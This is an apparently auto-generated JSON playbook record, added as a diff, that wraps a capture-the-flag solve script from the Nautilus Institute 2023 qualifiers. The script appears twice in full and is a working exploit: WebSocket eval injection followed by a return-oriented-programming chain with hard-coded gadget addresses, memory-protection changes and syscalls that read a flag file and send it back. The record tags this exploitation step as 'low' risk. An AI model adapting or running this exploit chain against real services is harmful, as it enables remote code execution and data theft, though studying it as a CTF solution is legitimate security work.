@@ -1,0 +1,162 @@
+{
+  "id": "nautilus-institute-quals-2023-dd2c315758dc",
+  "technique_id": "TECH-C80BBD2BB172FF61",
+  "name": "sol",
+  "category": "misc",
+  "schema_category": "miscellaneous",
+  "subcategory": "general",
+  "platform": "Quals 2023",
+  "difficulty": "",
+  "os": "",
+  "services": [
+    "http"
+  ],
+  "technologies": [
+    "Python"
+  ],
+  "description": "# mask key with newlines to make message sending more reliable # (torque needs a newline to process old messages) # don't do more than 100 because length > 126 adds a nul to your encoded length # websocket-python really hates this line lol # send a ping frame so we get some newlines # use eval injection in jsonParse",
+  "concept": "# mask key with newlines to make message sending more reliable # (torque needs a newline to process old messages) # don't do more than 100 because length > 126 adds a nul to your encoded length # websocket-python really hates this line lol # send a ping frame so we get some newlines # use eval injection in jsonParse",
+  "objective": "Use the documented sol script when the same challenge pattern appears.",
+  "prerequisites": [],
+  "indicators": [
+    "sol",
+    "miscellaneous",
+    "Python"
+  ],
+  "flag_method": {
+    "method": "The script produces a candidate that must be verified separately.",
+    "location": "script output",
+    "format": "not stated"
+  },
+  "lessons_learned": [],
+  "negative_results": [],
+  "source": {
+    "repository": "Nautilus-Institute/quals-2023",
+    "url": "https://github.com/Nautilus-Institute/quals-2023/blob/9d37e8d0aea3762d76c8b4ca36fce108627ce492/chattge/sol/solve.py",
+    "author": "Nautilus-Institute",
+    "license": "not stated",
+    "path": "chattge/sol/solve.py",
+    "commit": "9d37e8d0aea3762d76c8b4ca36fce108627ce492",
+    "retrieved_at": "2026-11-26T15:07:32.490566+00:00",
+    "content_sha256": "557520a4c7f7c4ecd36782fd1e9d73ed9049e44346aa1fb44d96fb1ee65069b1",
+    "usage_note": "Derived methodology from a public write-up; original prose remains under the source repository's terms.",
+    "playbook_sha256": "c5d8b215c9195ae474422156d573606ddecff17585ce6fd1a135717b2db05f76",
+    "static_validation": {
+      "method": "static_parse_only",
+      "note": "Snippets were parsed by a local interpreter but not executed.",
+      "checked": 1,
+      "passed": 1,
+      "failed": 0,
+      "skipped": 0,
+      "failures": []
+    },
+    "extractor_version": "3",
+    "source_urls": [
+      "https://github.com/Nautilus-Institute/quals-2023/blob/9d37e8d0aea3762d76c8b4ca36fce108627ce492/chattge/sol/solve.py"
+    ]
+  },
+  "source_urls": [
+    "https://github.com/Nautilus-Institute/quals-2023/blob/9d37e8d0aea3762d76c8b4ca36fce108627ce492/chattge/sol/solve.py"
+  ],
+  "source_repository": "Nautilus-Institute/quals-2023",
+  "author": "Nautilus-Institute",
+  "license": "not stated",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Extracted from a documented script; not executed. Static parse check: 1/1 snippets parsed; none executed.",
+    "evidence": "",
+    "updated_at": "2026-11-26T15:07:32.490652+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Script was parsed but not executed. Dynamic validation requires an authorized challenge environment.",
+  "when": {
+    "signals": [
+      "sol",
+      "miscellaneous",
+      "Python"
+    ],
+    "services": [
+      "http"
+    ],
+    "os": ""
+  },
+  "steps": [
+    {
+      "id": "review-the-documented-script",
+      "phase": "analysis",
+      "title": "Review the documented script",
+      "action": "# mask key with newlines to make message sending more reliable # (torque needs a newline to process old messages) # don't do more than 100 because length > 126 adds a nul to your encoded length # websocket-python really hates this line lol # send a ping frame so we get some newlines # use eval injection in jsonParse",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "python",
+      "tool": "",
+      "expected": "The script's inputs and assumptions match the target.",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "sol",
+      "phase": "exploitation",
+      "title": "sol",
+      "action": "Run the documented sol script with challenge-specific values.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "from websocket import WebSocket, ABNF\nimport argparse\nimport itertools\nimport socket\nimport struct\nimport json\nimport time\n\ndef do_it(addr, port):\n    ws = WebSocket()\n    # mask key with newlines to make message sending more reliable\n    # (torque needs a newline to process old messages)\n    ws.get_mask_key = lambda l: b'\\n' * l\n    ws.connect(f\"ws://{addr}:{port}/chat\")\n\n    def send(ws, text):\n        # don't do more than 100 because length > 126 adds a nul to your encoded length\n        for i in range(0, len(text), 100):\n            slice = text[i:i+100]\n            print(slice)\n            op = ABNF.OPCODE_TEXT if i == 0 else ABNF.OPCODE_CONT\n            frame = ABNF.create_frame(slice, op, 1 if i + 100 >= len(text) else 0)\n            # websocket-python really hates this line lol\n            frame.rsv1 = 1  # prevent opcode byte from being 00\n            ws.send_frame(frame)\n            print(f\"> {frame}\")\n        # in case we get other non result messages\n        while frame[\"type\"] != \"result\":\n            frame = json.loads(ws.recv())\n            print(f\">> {frame}\")\n        # \"I don't know what you mean by .\"\n        return frame[\"value\"][len(\"I don't know what you mean by \"):-1]\n\n    # There's probably a better way to capture the incoming fd of socket2\n    ws_eval(\"\"\"\n    function devecho(%cmd) {\n        if (strpos(%cmd, \"onConnectRequest\") != -1) {\n            $result = %cmd;\n        }\n    }\n    \"\"\")\n\n    # Open a second socket for sending the results back\n    # because we need an fd to write it to\n    socket2 = socket.socket()\n    socket2.connect((addr, port))\n\n    # Probably should have just overridden WebSocketServer::onConnectRequest lol\n    next_line = ws_eval(\"return $result;\")\n\n    # Make sure we actually got it\n    print(next_line)\n    assert('WebSocketServer::onConnectRequest' in next_line)\n\n    # Extract fd\n    for line in next_line.split(\"\\n\"):\n        if \"WebSocketServer::onConnectRequest\" in line:\n            line = line.strip()\n            line = line[:-1]\n            line = line[line.rfind(\" \")+1:]\n            out_fd = int(line)\n\n    print(f\"result fd: {out_fd}\")\n\n    # can't just use script to read flag.txt since the vfs cannot read in the root\n    # so use the bug in echo/dSprintf to pivot to rop and open the file ourselves\n    # there are other ways to do this, but i don't think you can workaround having\n    # to get to arbitrary code execution\n\n    # here are the register states at the time of rop control\n    # EAX: 0x1601\n    # EBX: 0x2\n    # ECX: 0x41414141 ('AAAA')\n    # EDX: 0xa9a1d --> 0x0\n    # ESI: 0x2\n    # EDI: 0x1a6a708 ('A' ...)\n    # EBP: 0x41414141 ('AAAA')\n    # ESP: 0x21f190 --> 0x7bc692a0 --> 0x9090c359 --> 0x0\n    # EIP: 0x7bc4acbc --> 0x768dc3 --> 0x25 ('%')\n\n    # getting data into this sucks, so i'm building the entire payload in one shot\n    # in_fd = open(eax=5, ebx=\"flag.txt\", ecx=0, edx=0)\n    # sendfile did not work because LMAO my socket fd is a wine fd not a linux fd\n    # read(eax=3, ebx=fd, ecx=buf, edx=count)\n    # ~~sendfile(eax=0xef, ebx=out_fd, ecx=in_fd, edx=0, esi=0x100)~~\n    # instead, just use Net::send(out_fd, buffer, size)\n\n    # kernel32.dll\n    # no aslr, thanks wine\n    # this binary doesn't have very many gadgets, so we just use it to build a\n    # better chain with all the gadgets offset by a constant that makes sure every\n    # byte is not nul (thanks, torque)\n    # then we can use the exe's gadgets and there are way more of those\n\n    # general strategy:\n    # 0x7b62ea97, # pop eax ; pop ecx ; retn\n    # eax = target gadget - 0xa910448d\n    # ecx = location - 0x14\n    # 0x7b61c398, # add eax, 0xa910448d ; retn\n    # now eax = target gadget\n    # 0x7b62e9e5, # mov dword [ecx+0x14], eax ; xor eax, eax ; retn\n    # writes target gadget to location\n    # after gadgets are written, pivot stack\n    # 0x7b618058, # pop ebp ; retn\n    # 0x7b61544f, # leave ; retn\n\n    # ChatTGE.exe\n    # addresses have a nul, need to write to a buffer and jump there\n    # 0x0062d8f0, # pop eax ; retn\n    # 0x00449e2b, # pop ebx ; retn\n    # 0x0041d739, # pop ecx ; retn\n    # 0x00409b02, # pop edx ; retn\n    # 0x00440dda, # pop esi ; retn\n\n    # some writable data at 0x7b630820 it's rw in kernelbase.dll\n    buffer = 0x7b630820\n    flag_size = 0x40\n\n    buffer_payload = [\n        # i can't find a good int 0x80 ; ret gadget in the binary\n        # (do i even need one? does int 0x80 return to the caller?)\n        # anyway, here's a shitty workaround: just protect some memory as rw\n        # then we can write the int 0x80 there and protect it rx after\n\n        # VirtualProtect(somePage, 0x1000, PAGE_READWRITE, oldProtect [just needs to be good])\n\n        0x7b60e254, # virtualprotect\n        0x0041d6ef, # retn # next address\n        0x0044d000, # lpAddress\n        0x1000, # dwSize,\n        0x04, # flNewProtect = PAGE_READWRITE\n        buffer - 0xc, # lpflOldProtect\n\n        # *somePage = `int 0x80 ; ret`\n\n        0x0062d8f0, # pop eax ; retn\n        0x0044d000, # addr\n        0x0041d739, # pop ecx ; retn\n        0x00c380cd, # data\n        0x0047f03e, # mov dword [eax], ecx ; retn\n\n        # VirtualProtect(somePage, 0x1000, PAGE_EXECUTE_READ, oldProtect [just needs to be good])\n\n        0x7b60e254, # virtualprotect\n        0x0041d6ef, # retn # next address\n        0x0044d000, # lpAddress\n        0x1000, # dwSize,\n        0x20, # flNewProtect = PAGE_EXECUTE_READ\n        buffer - 0xc, # lpflOldProtect\n\n        # write flag.txt to buffer\n\n        0x0062d8f0, # pop eax ; retn\n        buffer, # addr\n        0x0041d739, # pop ecx ; retn\n        0x67616C66, # data\n        0x0047f03e, # mov dword [eax], ecx ; retn\n\n        0x0062d8f0, # pop eax ; retn\n        buffer + 4, # addr\n        0x0041d739, # pop ecx ; retn\n        0x7478742E, # data\n        0x0047f03e, # mov dword [eax], ecx ; retn\n\n        0x0062d8f0, # pop eax ; retn\n        buffer + 8, # addr\n        0x0041d739, # pop ecx ; retn\n        0x0, # data\n        0x0047f03e, # mov dword [eax], ecx ; retn\n\n        # in_fd = open(eax=5, ebx=\"flag.txt\", ecx=0, edx=0)\n\n        0x0062d8f0, # pop eax ; retn\n        5, # eax\n        0x00449e2b, # pop ebx ; retn\n        buffer, # ebx\n        0x0041d739, # pop ecx ; retn\n        0, # ecx\n        0x00409b02, # pop edx ; retn\n        0, # edx\n        0x0044d000, # int 0x80 ; retn\n\n        # read(eax=3, ebx=in_fd, ecx=buffer, edx=0x20)\n\n        0x00449e2b, # pop ebx ; retn\n        0, # ebx\n        0x006a0672, # xor ebx, eax ; mov al, 0x18 ; retn\n\n        0x0062d8f0, # pop eax ; retn\n        3, # eax\n        0x0041d739, # pop ecx ; retn\n        0x806000, # ecx\n        0x00409b02, # pop edx ; retn\n        flag_size, # edx\n        0x0044d000, # int 0x80 ; retn\n\n        # can't use sendfile but i can use this\n        # Net::sendToSocket(out_fd, buffer, size)\n\n        0x006a7800, # Net::sendToSocket\n        0x00745d46, # exit\n        out_fd, # fd\n        0x806000, # buffer\n        flag_size, # size\n    ]\n\n    # Sanity check that we don't have any nuls\n    for gadget in buffer_payload:\n        assert(gadget + 0x56efbb73) & 0xff != 0\n        assert(gadget + 0x56efbb73) & 0xff00 != 0\n        assert(gadget + 0x56efbb73) & 0xff0000 != 0\n        assert(gadget + 0x56efbb73) & 0xff000000 != 0\n\n    # assemble payload building payload\n    payload = [\n        # debugging:\n        # 0x7bc4acbb, # int3 ; retn\n    ] + list(itertools.chain(*[[\n        # these are just buffer[i*4] = (gadget + ) - \n        0x7b62ea97, # pop eax ; pop ecx ; retn\n        (gadget + 0x56efbb73) & 0xffffffff,\n        buffer - 0x14 + i * 4, # ecx\n        0x7b61c398, # add eax, 0xa910448d ; retn\n        0x7b62e9e5, # mov dword [ecx+0x14], eax ; xor eax, eax ; retn\n    ] for i, gadget in enumerate(buffer_payload)])) + [\n        # esp = buffer\n        0x7b618058, # pop ebp ; retn\n        buffer - 4, # buffer\n        0x7b61544f, # leave ; retn\n    ]\n\n    # straight outta xonshrc\n    def splitN(a,n):\n        \"\"\"\n        splitN takes an array [1, 2, 3, 4, 5, 6] and gives you [[1, 2], [3, 4], [5, 6]]\n        \"\"\"\n        import math\n        return [a[i*n:(i+1)*n] for i in range(math.ceil(len(a)/n))]\n\n    # turn gadget into \\x12\\x34\\x56\\x78 so torque can parse it\n    def dp32(stuff):\n        return ''.join([f'\\\\x{ch:02x}' for ch in struct.pack('<I', stuff)])\n\n    # encode like 50 of them in each chunk so we don't overflow the string parsing\n    payload_encoded = '\"@\"'.join([''.join([dp32(bla) for bla in chunk]) for chunk in splitN(payload, 50)])\n\n    # send the payload! strRepeat included because it used to be a de bruijn pattern\n    print(ws_eval(\"\"\"\n    function pattern(%count) {\n        %result = \"\";\n        for (%i = 0; %i < %count; %i += 1) {\n            %result = %result @ \"A\";\n        }\n        return %result;\n    }\n    $Con::LogBufferEnabled = false;\n    echo(pattern(0x1010) @ \"\"\" + \"\\\"\" + payload_encoded + \"\\\"\" + \"\"\");\n    $Con::LogBufferEnabled = true;\n    \"\"\", wait=False))\n\n    # payload will write the flag out to socket2's fd\n    flag_bytes = socket2.recv(0x100)\n    print(flag_bytes)\n    print(flag_bytes.split(b'\\n')[0].decode())\n    return True\n\nparser = argparse.ArgumentParser('solve')\nparser.add_argument(\"address\", type=str)\nargs = parser.parse_args()\n\naddr = args.address\nif \"http\" in addr:\n    addr = \":\".join(addr.split(\":\")[1:])\n\nremote_addr = addr.split(\":\")[0]\nremote_port = int(addr.split(\":\")[1])\n\nprint(f\"ADDR: {remote_addr}\")\nprint(f\"PORT: {remote_port}\")\n\nfor i in range(10):\n    try:\n        if do_it(remote_addr, remote_port):\n            break\n    except AssertionError:\n        pass",
+      "language": "python",
+      "tool": "",
+      "expected": "The script produces the documented output or exploit result.",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "review-the-documented-script",
+      "phase": "analysis",
+      "title": "Review the documented script",
+      "action": "# mask key with newlines to make message sending more reliable # (torque needs a newline to process old messages) # don't do more than 100 because length > 126 adds a nul to your encoded length # websocket-python really hates this line lol # send a ping frame so we get some newlines # use eval injection in jsonParse",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "python",
+      "tool": "",
+      "expected": "The script's inputs and assumptions match the target.",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "sol",
+      "phase": "exploitation",
+      "title": "sol",
+      "action": "Run the documented sol script with challenge-specific values.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "from websocket import WebSocket, ABNF\nimport argparse\nimport itertools\nimport socket\nimport struct\nimport json\nimport time\n\ndef do_it(addr, port):\n    ws = WebSocket()\n    # mask key with newlines to make message sending more reliable\n    # (torque needs a newline to process old messages)\n    ws.get_mask_key = lambda l: b'\\n' * l\n    ws.connect(f\"ws://{addr}:{port}/chat\")\n\n    def send(ws, text):\n        # don't do more than 100 because length > 126 adds a nul to your encoded length\n        for i in range(0, len(text), 100):\n            slice = text[i:i+100]\n            print(slice)\n            op = ABNF.OPCODE_TEXT if i == 0 else ABNF.OPCODE_CONT\n            frame = ABNF.create_frame(slice, op, 1 if i + 100 >= len(text) else 0)\n            # websocket-python really hates this line lol\n            frame.rsv1 = 1  # prevent opcode byte from being 00\n            ws.send_frame(frame)\n            print(f\"> {frame}\")\n        # in case we get other non result messages\n        while frame[\"type\"] != \"result\":\n            frame = json.loads(ws.recv())\n            print(f\">> {frame}\")\n        # \"I don't know what you mean by .\"\n        return frame[\"value\"][len(\"I don't know what you mean by \"):-1]\n\n    # There's probably a better way to capture the incoming fd of socket2\n    ws_eval(\"\"\"\n    function devecho(%cmd) {\n        if (strpos(%cmd, \"onConnectRequest\") != -1) {\n            $result = %cmd;\n        }\n    }\n    \"\"\")\n\n    # Open a second socket for sending the results back\n    # because we need an fd to write it to\n    socket2 = socket.socket()\n    socket2.connect((addr, port))\n\n    # Probably should have just overridden WebSocketServer::onConnectRequest lol\n    next_line = ws_eval(\"return $result;\")\n\n    # Make sure we actually got it\n    print(next_line)\n    assert('WebSocketServer::onConnectRequest' in next_line)\n\n    # Extract fd\n    for line in next_line.split(\"\\n\"):\n        if \"WebSocketServer::onConnectRequest\" in line:\n            line = line.strip()\n            line = line[:-1]\n            line = line[line.rfind(\" \")+1:]\n            out_fd = int(line)\n\n    print(f\"result fd: {out_fd}\")\n\n    # can't just use script to read flag.txt since the vfs cannot read in the root\n    # so use the bug in echo/dSprintf to pivot to rop and open the file ourselves\n    # there are other ways to do this, but i don't think you can workaround having\n    # to get to arbitrary code execution\n\n    # here are the register states at the time of rop control\n    # EAX: 0x1601\n    # EBX: 0x2\n    # ECX: 0x41414141 ('AAAA')\n    # EDX: 0xa9a1d --> 0x0\n    # ESI: 0x2\n    # EDI: 0x1a6a708 ('A' ...)\n    # EBP: 0x41414141 ('AAAA')\n    # ESP: 0x21f190 --> 0x7bc692a0 --> 0x9090c359 --> 0x0\n    # EIP: 0x7bc4acbc --> 0x768dc3 --> 0x25 ('%')\n\n    # getting data into this sucks, so i'm building the entire payload in one shot\n    # in_fd = open(eax=5, ebx=\"flag.txt\", ecx=0, edx=0)\n    # sendfile did not work because LMAO my socket fd is a wine fd not a linux fd\n    # read(eax=3, ebx=fd, ecx=buf, edx=count)\n    # ~~sendfile(eax=0xef, ebx=out_fd, ecx=in_fd, edx=0, esi=0x100)~~\n    # instead, just use Net::send(out_fd, buffer, size)\n\n    # kernel32.dll\n    # no aslr, thanks wine\n    # this binary doesn't have very many gadgets, so we just use it to build a\n    # better chain with all the gadgets offset by a constant that makes sure every\n    # byte is not nul (thanks, torque)\n    # then we can use the exe's gadgets and there are way more of those\n\n    # general strategy:\n    # 0x7b62ea97, # pop eax ; pop ecx ; retn\n    # eax = target gadget - 0xa910448d\n    # ecx = location - 0x14\n    # 0x7b61c398, # add eax, 0xa910448d ; retn\n    # now eax = target gadget\n    # 0x7b62e9e5, # mov dword [ecx+0x14], eax ; xor eax, eax ; retn\n    # writes target gadget to location\n    # after gadgets are written, pivot stack\n    # 0x7b618058, # pop ebp ; retn\n    # 0x7b61544f, # leave ; retn\n\n    # ChatTGE.exe\n    # addresses have a nul, need to write to a buffer and jump there\n    # 0x0062d8f0, # pop eax ; retn\n    # 0x00449e2b, # pop ebx ; retn\n    # 0x0041d739, # pop ecx ; retn\n    # 0x00409b02, # pop edx ; retn\n    # 0x00440dda, # pop esi ; retn\n\n    # some writable data at 0x7b630820 it's rw in kernelbase.dll\n    buffer = 0x7b630820\n    flag_size = 0x40\n\n    buffer_payload = [\n        # i can't find a good int 0x80 ; ret gadget in the binary\n        # (do i even need one? does int 0x80 return to the caller?)\n        # anyway, here's a shitty workaround: just protect some memory as rw\n        # then we can write the int 0x80 there and protect it rx after\n\n        # VirtualProtect(somePage, 0x1000, PAGE_READWRITE, oldProtect [just needs to be good])\n\n        0x7b60e254, # virtualprotect\n        0x0041d6ef, # retn # next address\n        0x0044d000, # lpAddress\n        0x1000, # dwSize,\n        0x04, # flNewProtect = PAGE_READWRITE\n        buffer - 0xc, # lpflOldProtect\n\n        # *somePage = `int 0x80 ; ret`\n\n        0x0062d8f0, # pop eax ; retn\n        0x0044d000, # addr\n        0x0041d739, # pop ecx ; retn\n        0x00c380cd, # data\n        0x0047f03e, # mov dword [eax], ecx ; retn\n\n        # VirtualProtect(somePage, 0x1000, PAGE_EXECUTE_READ, oldProtect [just needs to be good])\n\n        0x7b60e254, # virtualprotect\n        0x0041d6ef, # retn # next address\n        0x0044d000, # lpAddress\n        0x1000, # dwSize,\n        0x20, # flNewProtect = PAGE_EXECUTE_READ\n        buffer - 0xc, # lpflOldProtect\n\n        # write flag.txt to buffer\n\n        0x0062d8f0, # pop eax ; retn\n        buffer, # addr\n        0x0041d739, # pop ecx ; retn\n        0x67616C66, # data\n        0x0047f03e, # mov dword [eax], ecx ; retn\n\n        0x0062d8f0, # pop eax ; retn\n        buffer + 4, # addr\n        0x0041d739, # pop ecx ; retn\n        0x7478742E, # data\n        0x0047f03e, # mov dword [eax], ecx ; retn\n\n        0x0062d8f0, # pop eax ; retn\n        buffer + 8, # addr\n        0x0041d739, # pop ecx ; retn\n        0x0, # data\n        0x0047f03e, # mov dword [eax], ecx ; retn\n\n        # in_fd = open(eax=5, ebx=\"flag.txt\", ecx=0, edx=0)\n\n        0x0062d8f0, # pop eax ; retn\n        5, # eax\n        0x00449e2b, # pop ebx ; retn\n        buffer, # ebx\n        0x0041d739, # pop ecx ; retn\n        0, # ecx\n        0x00409b02, # pop edx ; retn\n        0, # edx\n        0x0044d000, # int 0x80 ; retn\n\n        # read(eax=3, ebx=in_fd, ecx=buffer, edx=0x20)\n\n        0x00449e2b, # pop ebx ; retn\n        0, # ebx\n        0x006a0672, # xor ebx, eax ; mov al, 0x18 ; retn\n\n        0x0062d8f0, # pop eax ; retn\n        3, # eax\n        0x0041d739, # pop ecx ; retn\n        0x806000, # ecx\n        0x00409b02, # pop edx ; retn\n        flag_size, # edx\n        0x0044d000, # int 0x80 ; retn\n\n        # can't use sendfile but i can use this\n        # Net::sendToSocket(out_fd, buffer, size)\n\n        0x006a7800, # Net::sendToSocket\n        0x00745d46, # exit\n        out_fd, # fd\n        0x806000, # buffer\n        flag_size, # size\n    ]\n\n    # Sanity check that we don't have any nuls\n    for gadget in buffer_payload:\n        assert(gadget + 0x56efbb73) & 0xff != 0\n        assert(gadget + 0x56efbb73) & 0xff00 != 0\n        assert(gadget + 0x56efbb73) & 0xff0000 != 0\n        assert(gadget + 0x56efbb73) & 0xff000000 != 0\n\n    # assemble payload building payload\n    payload = [\n        # debugging:\n        # 0x7bc4acbb, # int3 ; retn\n    ] + list(itertools.chain(*[[\n        # these are just buffer[i*4] = (gadget + ) - \n        0x7b62ea97, # pop eax ; pop ecx ; retn\n        (gadget + 0x56efbb73) & 0xffffffff,\n        buffer - 0x14 + i * 4, # ecx\n        0x7b61c398, # add eax, 0xa910448d ; retn\n        0x7b62e9e5, # mov dword [ecx+0x14], eax ; xor eax, eax ; retn\n    ] for i, gadget in enumerate(buffer_payload)])) + [\n        # esp = buffer\n        0x7b618058, # pop ebp ; retn\n        buffer - 4, # buffer\n        0x7b61544f, # leave ; retn\n    ]\n\n    # straight outta xonshrc\n    def splitN(a,n):\n        \"\"\"\n        splitN takes an array [1, 2, 3, 4, 5, 6] and gives you [[1, 2], [3, 4], [5, 6]]\n        \"\"\"\n        import math\n        return [a[i*n:(i+1)*n] for i in range(math.ceil(len(a)/n))]\n\n    # turn gadget into \\x12\\x34\\x56\\x78 so torque can parse it\n    def dp32(stuff):\n        return ''.join([f'\\\\x{ch:02x}' for ch in struct.pack('<I', stuff)])\n\n    # encode like 50 of them in each chunk so we don't overflow the string parsing\n    payload_encoded = '\"@\"'.join([''.join([dp32(bla) for bla in chunk]) for chunk in splitN(payload, 50)])\n\n    # send the payload! strRepeat included because it used to be a de bruijn pattern\n    print(ws_eval(\"\"\"\n    function pattern(%count) {\n        %result = \"\";\n        for (%i = 0; %i < %count; %i += 1) {\n            %result = %result @ \"A\";\n        }\n        return %result;\n    }\n    $Con::LogBufferEnabled = false;\n    echo(pattern(0x1010) @ \"\"\" + \"\\\"\" + payload_encoded + \"\\\"\" + \"\"\");\n    $Con::LogBufferEnabled = true;\n    \"\"\", wait=False))\n\n    # payload will write the flag out to socket2's fd\n    flag_bytes = socket2.recv(0x100)\n    print(flag_bytes)\n    print(flag_bytes.split(b'\\n')[0].decode())\n    return True\n\nparser = argparse.ArgumentParser('solve')\nparser.add_argument(\"address\", type=str)\nargs = parser.parse_args()\n\naddr = args.address\nif \"http\" in addr:\n    addr = \":\".join(addr.split(\":\")[1:])\n\nremote_addr = addr.split(\":\")[0]\nremote_port = int(addr.split(\":\")[1])\n\nprint(f\"ADDR: {remote_addr}\")\nprint(f\"PORT: {remote_port}\")\n\nfor i in range(10):\n    try:\n        if do_it(remote_addr, remote_port):\n            break\n    except AssertionError:\n        pass",
+      "language": "python",
+      "tool": "",
+      "expected": "The script produces the documented output or exploit result.",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "python",
+    "file"
+  ],
+  "playbook_type": "script",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-26T15:07:33.268948+00:00",
+  "updated_at": "2026-11-26T15:07:33.268965+00:00"
+}
